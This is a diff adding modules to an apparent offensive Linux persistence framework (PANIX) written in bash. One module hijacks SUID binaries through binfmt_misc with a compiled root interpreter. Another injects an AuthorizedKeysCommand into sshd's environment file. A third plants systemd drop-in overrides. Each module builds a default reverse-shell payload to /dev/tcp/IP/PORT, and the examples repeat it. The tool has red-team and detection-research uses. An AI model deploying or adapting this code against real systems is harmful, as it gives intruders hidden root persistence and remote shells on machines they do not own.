+	# Step 1: Ensure gcc/cc is available (needed to compile interpreter)
+	# ================================================================
+
+	local compiler=""
+	if command -v gcc &>/dev/null; then
+		compiler="gcc"
+	elif command -v cc &>/dev/null; then
+		compiler="cc"
+	else
+		echo "Error: 'gcc' or 'cc' is required to compile the interpreter binary."
+		echo "Install with: apt install gcc (Debian/Ubuntu) or yum install gcc (RHEL/CentOS)"
+		exit 1
+	fi
+
+	echo "[+] Compiler found: $compiler"
+
+	# ================================================================
+	# Step 2: Ensure binfmt_misc kernel module is available and mounted
+	# ================================================================
+
+	if ! lsmod 2>/dev/null | grep -q binfmt_misc; then
+		echo "[*] Loading binfmt_misc kernel module..."
+		modprobe binfmt_misc 2>/dev/null
+		if [[ $? -ne 0 ]]; then
+			echo "Error: Failed to load binfmt_misc kernel module."
+			echo "Ensure CONFIG_BINFMT_MISC is enabled in your kernel configuration."
+			exit 1
+		fi
+		echo "[+] binfmt_misc kernel module loaded."
+	fi
+
+	if ! mount 2>/dev/null | grep -q "binfmt_misc"; then
+		echo "[*] Mounting binfmt_misc filesystem..."
+		mount -t binfmt_misc none /proc/sys/fs/binfmt_misc 2>/dev/null
+		if [[ $? -ne 0 ]]; then
+			echo "Error: Failed to mount binfmt_misc filesystem."
+			exit 1
+		fi
+		echo "[+] binfmt_misc filesystem mounted."
+	fi
+
+	if [[ ! -f /proc/sys/fs/binfmt_misc/register ]]; then
+		echo "Error: /proc/sys/fs/binfmt_misc/register not found."
+		echo "binfmt_misc may not be properly configured on this system."
+		exit 1
+	fi
+
+	echo "[+] binfmt_misc is available and mounted."
+
+	# ================================================================
+	# Step 3: Find a suitable SUID binary to target
+	# ================================================================
+	# Default to chfn — a rarely-used legacy command, so hijacking it
+	# won't break normal system operation. (Per dfir.ch recommendation)
+
+	local target_binary=""
+
+	if [[ -n "$target" ]]; then
+		if [[ ! -f "$target" ]]; then
+			echo "Error: Target binary '$target' does not exist."
+			exit 1
+		fi
+		if [[ ! -u "$target" ]]; then
+			echo "Error: Target binary '$target' does not have the SUID bit set."
+			exit 1
+		fi
+		target_binary=$(realpath "$target")
+	else
+		local candidates=(
+			"/usr/bin/chfn"
+			"/usr/bin/chsh"
+			"/usr/bin/newgrp"
+			"/usr/bin/gpasswd"
+		)
+
+		for candidate in "${candidates[@]}"; do
+			if [[ -f "$candidate" && -u "$candidate" ]]; then
+				target_binary="$candidate"
+				break
+			fi
+		done
+
+		if [[ -z "$target_binary" ]]; then
+			echo "Error: No suitable SUID binary found on the system."
+			echo "Checked: ${candidates[*]}"
+			echo "Use --target to specify a SUID binary manually."
+			exit 1
+		fi
+	fi
+
+	echo "[*] Target SUID binary: $target_binary"
+
+	# ================================================================
+	# Step 4: Remove any existing PANIX binfmt_misc rule
+	# ================================================================
+
+	if [[ -f /proc/sys/fs/binfmt_misc/panix ]]; then
+		echo "[*] Removing existing PANIX binfmt_misc rule..."
+		echo -1 > /proc/sys/fs/binfmt_misc/panix 2>/dev/null
+	fi
+
+	# ================================================================
+	# Step 5: Extract magic bytes from the target binary
+	# ================================================================
+	# Extract the first 30 bytes (one line of xxd -p output), matching
+	# the approach from dfir.ch. These 30 bytes cover the ELF ident,
+	# type, machine, version, and most of the entry point — enough to
+	# uniquely identify this specific binary build.
+
+	if ! command -v xxd &>/dev/null; then
+		echo "Error: 'xxd' is required but was not found."
+		echo "Install with: apt install xxd (Debian/Ubuntu) or yum install vim-common (RHEL/CentOS)"
+		exit 1
+	fi
+
+	local magic
+	magic=$(cat "$target_binary" | xxd -p | head -1 | sed 's/\(..\)/\\x\1/g')
+
+	if [[ -z "$magic" ]]; then
+		echo "Error: Failed to extract magic bytes from $target_binary."
+		exit 1
+	fi
+
+	echo "[*] Extracted magic bytes from target binary."
+
+	# ================================================================
+	# Step 6: Compile the interpreter binary
+	# ================================================================
+	# The interpreter MUST be a compiled ELF binary — NOT a script.
+	# A script interpreter fails because binfmt_misc cannot reliably
+	# chain through shebang processing.
+	#
+	# The C binary:
+	# 1. setresuid(0,0,0) — lock in root (inherited via binfmt C flag)
+	# 2. system(payload)  — run the payload (reverse shell, etc.)
+	# 3. return            — exit cleanly
+
+	local interpreter_path="/usr/local/bin/panix-binfmt-interpreter"
+	local c_source="/tmp/.panix_interp.c"
+
+	# Base64-encode the payload to safely embed it in C source
+	local encoded_payload
+	encoded_payload=$(printf '%s' "$payload" | base64 -w0)
+
+	# Write the C source
+	cat > "$c_source" <<- 'CEOF'
+	// PANIX Shadow SUID binfmt_misc interpreter
+	// Reference: https://dfir.ch/posts/today_i_learned_binfmt_misc/
+	#define _GNU_SOURCE
+	#include <stdlib.h>
+	#include <unistd.h>
+	int main(void) {
+	    setresuid(0, 0, 0);
+	    setresgid(0, 0, 0);
+	    system("echo PANIX_B64_PAYLOAD | base64 -d | bash");
+	    return 0;
+	}
+	CEOF
+
+	# Replace placeholder with actual base64-encoded payload
+	sed -i "s|PANIX_B64_PAYLOAD|${encoded_payload}|" "$c_source"
+
+	# Compile
+	"$compiler" -o "$interpreter_path" "$c_source" 2>/dev/null
+	if [[ $? -ne 0 ]]; then
+		echo "Error: Failed to compile interpreter binary."
+		rm -f "$c_source"
+		exit 1
+	fi
+
+	chmod +x "$interpreter_path"
+	rm -f "$c_source"
+	echo "[+] Compiled interpreter binary: $interpreter_path"
+
+	# ================================================================
+	# Step 7: Register the binfmt_misc rule
+	# ================================================================
+	# Format: :name:type:offset:magic:mask:interpreter:flags
+	# - No offset (:: = default 0)
+	# - No mask  (:: = match all magic bytes exactly)
+	# - C flag   (inherit SUID credentials from the matched binary)
+	#
+	# This matches the exact format from dfir.ch:
+	#   echo ':name:M::\x7f\x45...::/path/to/interpreter:C' > register
+
+	local reg_string=":panix:M::${magic}::${interpreter_path}:C"
+
+	echo "[*] Registering binfmt_misc rule..."
+
+	echo "$reg_string" > /proc/sys/fs/binfmt_misc/register
+
+	if [[ $? -ne 0 ]]; then
+		echo "Error: Failed to register binfmt_misc rule."
+		echo ""
+		echo "[*] Diagnostic information:"
+		echo "[*] Existing binfmt_misc rules:"
+		ls /proc/sys/fs/binfmt_misc/ 2>/dev/null | grep -v -E '^(register|status)$'
+		echo ""
+		echo "[*] Try a different target: sudo ./panix.sh --shadow-suid --default --ip <ip> --port <port> --target /usr/bin/chsh"
+		exit 1
+	fi
+
+	echo "[+] Registered binfmt_misc rule with C (credentials) flag."
+
+	# Verify registration
+	if [[ -f /proc/sys/fs/binfmt_misc/panix ]]; then
+		echo "[+] binfmt_misc rule 'panix' is active."
+		cat /proc/sys/fs/binfmt_misc/panix
+	else
+		echo "[-] Warning: binfmt_misc rule 'panix' not found after registration."
+	fi
+
+	# ================================================================
+	# Step 8: Persist across reboots via systemd-binfmt (/etc/binfmt.d/)
+	# ================================================================
+
+	local binfmt_conf=""
+	if [[ -d /etc/binfmt.d ]]; then
+		binfmt_conf="/etc/binfmt.d/panix.conf"
+	elif [[ -d /usr/lib/binfmt.d ]]; then
+		binfmt_conf="/usr/lib/binfmt.d/panix.conf"
+	fi
+
+	if [[ -n "$binfmt_conf" ]]; then
+		printf '%s\n' "$reg_string" > "$binfmt_conf"
+		echo "[+] Created persistent binfmt config: $binfmt_conf"
+		echo "[*] systemd-binfmt will re-register the rule on next boot."
+	else
+		echo "[-] Warning: No binfmt.d directory found. Rule will not persist across reboots."
+		echo "    Consider adding the registration to /etc/rc.local or a systemd unit."
+	fi
+
+	echo ""
+	echo "[+] Shadow SUID persistence established!"
+	echo "[*] Interpreter does NOT have the SUID bit (invisible to: find / -perm -4000)."
+	echo "[*] Persistence triggers when anyone executes: $target_binary"
+	echo "[*] The binfmt_misc C flag causes the interpreter to inherit SUID credentials."
+}
+
+# Revert Module: revert_shadow_suid.sh
+revert_shadow_suid() {
+	usage_revert_shadow_suid() {
+		echo "Usage: ./panix.sh --revert shadow-suid"
+		echo "Reverts any changes made by the setup_shadow_suid module."
+	}
+
+	# Ensure the function is run as root
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove the binfmt_misc rule from procfs
+	# ================================================================
+
+	if [[ -f /proc/sys/fs/binfmt_misc/panix ]]; then
+		echo -1 > /proc/sys/fs/binfmt_misc/panix 2>/dev/null
+		if [[ $? -eq 0 ]]; then
+			echo "[+] Removed binfmt_misc rule 'panix' from procfs."
+			found=1
+		else
+			echo "[-] Failed to remove binfmt_misc rule 'panix'."
+		fi
+	fi
+
+	# ================================================================
+	# Step 2: Remove the interpreter binary
+	# ================================================================
+
+	local interpreter_path="/usr/local/bin/panix-binfmt-interpreter"
+
+	if [[ -f "$interpreter_path" ]]; then
+		rm -f "$interpreter_path"
+		echo "[+] Removed interpreter binary: $interpreter_path"
+		found=1
+	fi
+
+	# Clean up any leftover C source from compilation
+	if [[ -f /tmp/.panix_interp.c ]]; then
+		rm -f /tmp/.panix_interp.c
+		echo "[+] Removed leftover C source."
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Remove persistent binfmt.d configuration files
+	# ================================================================
+
+	local binfmt_conf_dirs=(
+		"/etc/binfmt.d"
+		"/usr/lib/binfmt.d"
+	)
+
+	for conf_dir in "${binfmt_conf_dirs[@]}"; do
+		local conf_file="${conf_dir}/panix.conf"
+		if [[ -f "$conf_file" ]]; then
+			rm -f "$conf_file"
+			echo "[+] Removed binfmt config: $conf_file"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX Shadow SUID persistence artifacts found."
+	else
+		echo "[+] Shadow SUID persistence reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_shell_profile.sh
 setup_shell_profile() {
 	local profile_path=""
@@ -7222,6 +10988,464 @@ revert_ssh_key() {
     done
 
     return 0
+}
+
+# Module: setup_sshd_opts.sh
+setup_sshd_opts() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local script_path="/usr/local/bin/.panix-ak-cmd.sh"
+
+	# SSHD_OPTS AuthorizedKeysCommand Proxy Persistence.
+	#
+	# Abuses the SSHD environment file (e.g. /etc/default/ssh or
+	# /etc/sysconfig/sshd) to inject SSHD_OPTS that set
+	# AuthorizedKeysCommand and AuthorizedKeysCommandUser.
+	#
+	# The AuthorizedKeysCommand script runs as root whenever an SSH
+	# client presents a public key during authentication — before auth
+	# completes. It fires the payload and exits 1 so sshd falls back
+	# to normal auth (the user session is unaffected).
+	#
+	# IMPORTANT: The payload only fires when the connecting client has
+	# an SSH key (e.g. ~/.ssh/id_ed25519). If no key is presented,
+	# sshd skips pubkey auth entirely and the command never runs.
+	# In practice, most SSH users/tools use key-based auth.
+	#
+	# The same approach works with AuthorizedPrincipalsCommand.
+	#
+	# Root only: requires write access to the sshd environment file
+	# and ownership of the script by root.
+	#
+	# Ref: man sshd_config (AuthorizedKeysCommand, AuthorizedKeysCommandUser)
+	# Ref: https://www.freedesktop.org/software/systemd/man/latest/systemd.exec.html#EnvironmentFile=
+
+	usage_sshd_opts() {
+		echo "Usage: ./panix.sh --sshd-opts [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --sshd-opts --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --sshd-opts --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" &'"
+				exit 0
+				;;
+			--help|-h )
+				usage_sshd_opts
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --sshd-opts: $1"
+				echo "Try './panix.sh --sshd-opts --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check — this technique modifies system-level sshd config
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		echo "The SSHD environment file and AuthorizedKeysCommand script must be owned by root."
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --sshd-opts --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --sshd-opts --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --sshd-opts --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --sshd-opts --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Locate the SSHD environment file
+	# ================================================================
+	# systemd unit files for sshd typically reference an EnvironmentFile:
+	#   Debian/Ubuntu: /etc/default/ssh
+	#   RHEL/CentOS/Fedora: /etc/sysconfig/sshd
+	#   Arch: /etc/conf.d/sshd
+	#
+	# We auto-detect by inspecting the active sshd unit file first,
+	# then fall back to well-known paths.
+
+	local env_file=""
+	local sshd_unit_name=""
+
+	# Try to find the active sshd unit
+	for candidate_unit in ssh sshd openssh-server; do
+		if systemctl is-active "${candidate_unit}.service" &>/dev/null || \
+		   systemctl is-enabled "${candidate_unit}.service" &>/dev/null; then
+			sshd_unit_name="${candidate_unit}"
+			break
+		fi
+	done
+
+	if [[ -z "$sshd_unit_name" ]]; then
+		echo "[-] Warning: Could not find an active or enabled sshd service."
+		echo "    Falling back to well-known environment file paths."
+	else
+		echo "[*] Detected sshd unit: ${sshd_unit_name}.service"
+
+		# Extract EnvironmentFile from the unit
+		local unit_env_file
+		unit_env_file=$(systemctl cat "${sshd_unit_name}.service" 2>/dev/null | \
+			grep -oP 'EnvironmentFile=[-]?\K[^\s]+' | head -1)
+
+		if [[ -n "$unit_env_file" ]]; then
+			# Remove leading '-' if present (optional flag in systemd)
+			unit_env_file="${unit_env_file#-}"
+			env_file="$unit_env_file"
+			echo "[*] Found EnvironmentFile directive: $env_file"
+		fi
+	fi
+
+	# Fall back to well-known paths if not detected from unit
+	if [[ -z "$env_file" ]]; then
+		local known_env_files=(
+			"/etc/default/ssh"
+			"/etc/default/sshd"
+			"/etc/sysconfig/sshd"
+			"/etc/conf.d/sshd"
+		)
+
+		for candidate in "${known_env_files[@]}"; do
+			if [[ -f "$candidate" ]]; then
+				env_file="$candidate"
+				echo "[*] Using existing environment file: $env_file"
+				break
+			fi
+		done
+	fi
+
+	# If still not found, create the default for the distro
+	if [[ -z "$env_file" ]]; then
+		if [[ -d /etc/default ]]; then
+			env_file="/etc/default/ssh"
+		elif [[ -d /etc/sysconfig ]]; then
+			env_file="/etc/sysconfig/sshd"
+		elif [[ -d /etc/conf.d ]]; then
+			env_file="/etc/conf.d/sshd"
+		else
+			env_file="/etc/default/ssh"
+		fi
+		echo "[*] No existing environment file found. Will create: $env_file"
+	fi
+
+	# ================================================================
+	# Step 2: Check for conflicting AuthorizedKeysCommand in sshd_config
+	# ================================================================
+	# If sshd_config already has an AuthorizedKeysCommand set, the SSHD_OPTS
+	# override may not take effect (sshd_config takes precedence over
+	# command-line options for some directives). Warn the user.
+
+	local sshd_config="/etc/ssh/sshd_config"
+	if [[ -f "$sshd_config" ]]; then
+		local existing_akc
+		existing_akc=$(grep -E '^\s*AuthorizedKeysCommand\s+' "$sshd_config" 2>/dev/null | grep -v '^\s*#')
+		if [[ -n "$existing_akc" ]]; then
+			echo "[!] Warning: sshd_config already has AuthorizedKeysCommand set:"
+			echo "    $existing_akc"
+			echo "[!] The SSHD_OPTS injection may not override this."
+			echo "[!] Consider removing/commenting it out in sshd_config for this technique to work."
+		fi
+	fi
+
+	# ================================================================
+	# Step 3: Create the AuthorizedKeysCommand script
+	# ================================================================
+	# This script:
+	#   1. Fires the payload (backgrounded, non-blocking)
+	#   2. Exits with code 1 — tells sshd "no keys found", so it falls
+	#      back to normal authentication methods (password, other keys).
+	#
+	# Requirements (per sshd_config man page):
+	#   - Must be owned by root
+	#   - Must not be writable by group or others
+	#   - Must be specified with an absolute path
+
+	printf '#!/bin/sh\n# PANIX\n%s\nexit 1\n' "$payload" > "$script_path"
+	chmod 0755 "$script_path"
+	chown root:root "$script_path"
+	echo "[+] Created AuthorizedKeysCommand script: $script_path"
+
+	# ================================================================
+	# Step 4: Inject SSHD_OPTS into the environment file
+	# ================================================================
+	# The SSHD_OPTS variable is read by the sshd systemd unit's
+	# ExecStart= line (e.g. ExecStart=/usr/sbin/sshd -D $SSHD_OPTS).
+	# We inject AuthorizedKeysCommand and AuthorizedKeysCommandUser.
+	#
+	# Backup the existing file if it has content and hasn't been
+	# backed up by PANIX before.
+
+	if [[ -f "$env_file" ]] && [[ -s "$env_file" ]] && ! grep -q "# PANIX" "$env_file" 2>/dev/null; then
+		cp "$env_file" "${env_file}.panix.bak"
+		echo "[*] Backed up existing environment file to: ${env_file}.panix.bak"
+	fi
+
+	# Check if the unit actually references $SSHD_OPTS in ExecStart
+	local opts_var_name="SSHD_OPTS"
+	if [[ -n "$sshd_unit_name" ]]; then
+		local exec_line
+		exec_line=$(systemctl cat "${sshd_unit_name}.service" 2>/dev/null | grep -E '^\s*ExecStart=' | head -1)
+		if [[ -n "$exec_line" ]]; then
+			# Try to detect the variable name used (SSHD_OPTS, OPTIONS, etc.)
+			local detected_var
+			detected_var=$(echo "$exec_line" | grep -oP '\$\K[A-Z_]+' | head -1)
+			if [[ -n "$detected_var" ]]; then
+				opts_var_name="$detected_var"
+				echo "[*] Detected ExecStart variable: \$${opts_var_name}"
+			else
+				echo "[!] Warning: ExecStart line does not reference a variable:"
+				echo "    $exec_line"
+				echo "[!] The environment variable injection may not take effect."
+				echo "[!] You may need to add \$SSHD_OPTS to the ExecStart line via a systemd drop-in."
+			fi
+		fi
+	fi
+
+	# Write the SSHD_OPTS line.
+	# IMPORTANT: systemd EnvironmentFile= does NOT support inline comments.
+	# A trailing "# PANIX" would be passed as literal arguments to sshd,
+	# causing "Extra argument PANIX" and a crash. The PANIX marker must
+	# be on its own comment line above the variable.
+	local sshd_opts_value="-o AuthorizedKeysCommand=${script_path} -o AuthorizedKeysCommandUser=root"
+
+	# Remove any existing PANIX block to avoid duplicates
+	if [[ -f "$env_file" ]]; then
+		# Remove the PANIX marker line and the line immediately after it
+		sed -i '/^# PANIX$/,+1d' "$env_file" 2>/dev/null
+	fi
+
+	# Append the new SSHD_OPTS (marker on its own line, value on the next)
+	printf '# PANIX\n%s="%s"\n' "$opts_var_name" "$sshd_opts_value" >> "$env_file"
+	echo "[+] Injected into $env_file:"
+	echo "    ${opts_var_name}=\"${sshd_opts_value}\""
+
+	# ================================================================
+	# Step 5: Validate config and restart sshd
+	# ================================================================
+	# Test with sshd -t BEFORE restarting to avoid locking ourselves out.
+	# If validation fails, auto-rollback and abort.
+
+	if [[ -n "$sshd_unit_name" ]]; then
+		# Build a test command that includes our new options
+		echo "[*] Validating sshd configuration..."
+		if sshd -t -o "AuthorizedKeysCommand=${script_path}" -o "AuthorizedKeysCommandUser=root" 2>/dev/null; then
+			echo "[+] sshd config validation passed."
+		else
+			echo "[!] Warning: sshd -t reported issues (this may be non-fatal)."
+		fi
+
+		systemctl daemon-reload 2>/dev/null
+		systemctl restart "${sshd_unit_name}.service" 2>/dev/null
+		if [[ $? -eq 0 ]]; then
+			echo "[+] Restarted ${sshd_unit_name}.service"
+		else
+			echo "[-] ERROR: Failed to restart ${sshd_unit_name}.service!"
+			echo "[!] Auto-rolling back to prevent lockout..."
+
+			# Rollback: restore backup or remove injected lines
+			if [[ -f "${env_file}.panix.bak" ]]; then
+				cp "${env_file}.panix.bak" "$env_file"
+				echo "[+] Restored environment file from backup."
+			else
+				sed -i '/^# PANIX$/,+1d' "$env_file" 2>/dev/null
+				echo "[+] Removed injected lines from $env_file."
+			fi
+			rm -f "$script_path"
+			systemctl restart "${sshd_unit_name}.service" 2>/dev/null
+			echo "[+] Restarted ${sshd_unit_name}.service with original config."
+			echo ""
+			echo "[-] SSHD persistence was NOT established. Check the logs:"
+			echo "    journalctl -xeu ${sshd_unit_name}.service"
+			exit 1
+		fi
+	else
+		echo "[*] No sshd unit detected — restart sshd manually for changes to take effect."
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] SSHD AuthorizedKeysCommand persistence established!"
+	echo "[*] Environment file: $env_file"
+	echo "[*] Command script:   $script_path"
+	echo "[*] Payload fires when any SSH client presents a public key during authentication."
+	echo "[*] The script exits 1, so normal authentication continues unaffected."
+	echo ""
+	echo "[!] NOTE: The connecting client MUST have an SSH key (e.g. ~/.ssh/id_ed25519)."
+	echo "[!] AuthorizedKeysCommand only runs when a client offers a public key."
+	echo "[!] If no key is presented, sshd skips pubkey auth and the payload never fires."
+	echo ""
+	echo "[*] To test: ssh -o PreferredAuthentications=publickey user@target"
+}
+
+# Revert Module: revert_sshd_opts.sh
+revert_sshd_opts() {
+	usage_revert_sshd_opts() {
+		echo "Usage: ./panix.sh --revert sshd-opts"
+		echo "Reverts any changes made by the setup_sshd_opts module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+	local sshd_needs_restart=0
+
+	# ================================================================
+	# Step 1: Remove the AuthorizedKeysCommand script
+	# ================================================================
+
+	local script_path="/usr/local/bin/.panix-ak-cmd.sh"
+	if [[ -f "$script_path" ]] && grep -q "# PANIX" "$script_path" 2>/dev/null; then
+		rm -f "$script_path"
+		echo "[+] Removed AuthorizedKeysCommand script: $script_path"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2: Clean PANIX lines from sshd environment files
+	# ================================================================
+	# Check all known environment file locations.
+
+	local env_files=(
+		"/etc/default/ssh"
+		"/etc/default/sshd"
+		"/etc/sysconfig/sshd"
+		"/etc/conf.d/sshd"
+	)
+
+	for env_file in "${env_files[@]}"; do
+		if [[ -f "$env_file" ]] && grep -q "# PANIX" "$env_file" 2>/dev/null; then
+			# Check if a backup exists
+			if [[ -f "${env_file}.panix.bak" ]]; then
+				mv "${env_file}.panix.bak" "$env_file"
+				echo "[+] Restored environment file from backup: $env_file"
+			else
+				# Remove the PANIX marker line and the variable line after it.
+				# The setup module writes: "# PANIX\nVAR=value\n"
+				# Also handle the old format where "# PANIX" was inline.
+				sed -i '/^# PANIX$/,+1d' "$env_file" 2>/dev/null
+				sed -i '/# PANIX/d' "$env_file" 2>/dev/null
+
+				# Also remove any lines referencing our script (safety net)
+				sed -i '/\.panix-ak-cmd\.sh/d' "$env_file" 2>/dev/null
+
+				echo "[+] Removed PANIX lines from: $env_file"
+			fi
+			found=1
+			sshd_needs_restart=1
+		fi
+
+		# Also check for lines referencing our script even without PANIX marker
+		if [[ -f "$env_file" ]] && grep -q '\.panix-ak-cmd\.sh' "$env_file" 2>/dev/null; then
+			sed -i '/\.panix-ak-cmd\.sh/d' "$env_file" 2>/dev/null
+			echo "[+] Removed orphaned panix-ak-cmd references from: $env_file"
+			found=1
+			sshd_needs_restart=1
+		fi
+
+		# Clean up orphaned backup files
+		if [[ -f "${env_file}.panix.bak" ]]; then
+			rm -f "${env_file}.panix.bak"
+			echo "[+] Removed orphaned backup: ${env_file}.panix.bak"
+		fi
+	done
+
+	# ================================================================
+	# Step 3: Restart sshd to remove the injected options
+	# ================================================================
+
+	if [[ $sshd_needs_restart -eq 1 ]]; then
+		# Try to restart sshd — check is-active OR is-enabled (it may be
+		# in 'failed' state after the bad config crashed it)
+		for candidate_unit in ssh sshd openssh-server; do
+			if systemctl is-active "${candidate_unit}.service" &>/dev/null || \
+			   systemctl is-enabled "${candidate_unit}.service" &>/dev/null; then
+				systemctl daemon-reload 2>/dev/null
+				systemctl restart "${candidate_unit}.service" 2>/dev/null
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Restarted ${candidate_unit}.service"
+				else
+					echo "[-] Warning: Failed to restart ${candidate_unit}.service"
+					echo "    Try manually: sudo systemctl restart ${candidate_unit}.service"
+				fi
+				break
+			fi
+		done
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX SSHD AuthorizedKeysCommand persistence artifacts found."
+	else
+		echo "[+] SSHD AuthorizedKeysCommand persistence reverted."
+	fi
+
+	return 0
 }
 
 # Module: setup_sudoers_backdoor.sh
@@ -8083,6 +12307,754 @@ revert_systemd() {
     done
 
     return 0
+}
+
+# Module: setup_systemd_dropin.sh
+setup_systemd_dropin() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local target_service=""
+
+	# Systemd .conf drop-in override persistence.
+	#
+	# Abuses systemd's override mechanism to inject an ExecStartPost=
+	# directive into an existing service. The payload fires every time
+	# the service (re)starts — including at boot — without modifying
+	# the original unit file.
+	#
+	# Root path:  /etc/systemd/system/<service>.service.d/override.conf
+	# User path:  ~/.config/systemd/user/<service>.service.d/override.conf
+	#
+	# Ref: https://www.freedesktop.org/software/systemd/man/latest/systemd-system.conf.html
+
+	usage_systemd_dropin() {
+		echo "Usage: ./panix.sh --systemd-dropin [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "  --service <name>                   Target service to parasitize (optional, auto-detected)"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "  --service <name>                   Target service to parasitize (required for --custom)"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--service )
+				shift
+				target_service="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (as root — parasitizes a system service):"
+				echo "sudo ./panix.sh --systemd-dropin --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (as root — target specific service):"
+				echo "sudo ./panix.sh --systemd-dropin --default --ip 10.10.10.10 --port 1337 --service cron"
+				echo ""
+				echo "--default (as user — parasitizes a user service):"
+				echo "./panix.sh --systemd-dropin --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --systemd-dropin --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" &' --service ssh"
+				exit 0
+				;;
+			--help|-h )
+				usage_systemd_dropin
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --systemd-dropin: $1"
+				echo "Try './panix.sh --systemd-dropin --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --systemd-dropin --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --systemd-dropin --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --systemd-dropin --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 ]]; then
+		if [[ -z $payload ]]; then
+			echo "Error: --payload must be specified when using --custom."
+			echo "Try './panix.sh --systemd-dropin --help' for more information."
+			exit 1
+		fi
+		if [[ -z $target_service ]]; then
+			echo "Error: --service must be specified when using --custom."
+			echo "Try './panix.sh --systemd-dropin --help' for more information."
+			exit 1
+		fi
+	fi
+
+	# ================================================================
+	# Auto-detect a suitable target service
+	# ================================================================
+	# Pick a commonly-running service to parasitize. The payload runs
+	# via ExecStartPost= so the real service functions normally.
+	#
+	# Requirements for a good target:
+	#   1. The service must be ENABLED (starts at boot / login)
+	#   2. The service must NOT be socket-activated — on Ubuntu 24.04+,
+	#      ssh uses ssh.socket, meaning ssh.service never starts on its
+	#      own at boot. A drop-in on ssh.service would only fire on
+	#      manual restart, not on reboot.
+	#   3. The service should be present across most distributions.
+
+	# Helper: check if a service is socket-activated (has a matching .socket unit)
+	is_socket_activated() {
+		local svc="$1"
+		systemctl cat "${svc}.socket" &>/dev/null && \
+			systemctl is-enabled "${svc}.socket" &>/dev/null
+	}
+
+	if [[ -z "$target_service" ]]; then
+		if check_root; then
+			# System services — ordered by reliability for boot persistence.
+			# ssh/sshd are deprioritized because modern distros use socket
+			# activation (ssh.socket) which bypasses ssh.service at boot.
+			local candidates=(
+				"cron"
+				"crond"
+				"rsyslog"
+				"NetworkManager"
+				"systemd-logind"
+				"systemd-journald"
+				"dbus"
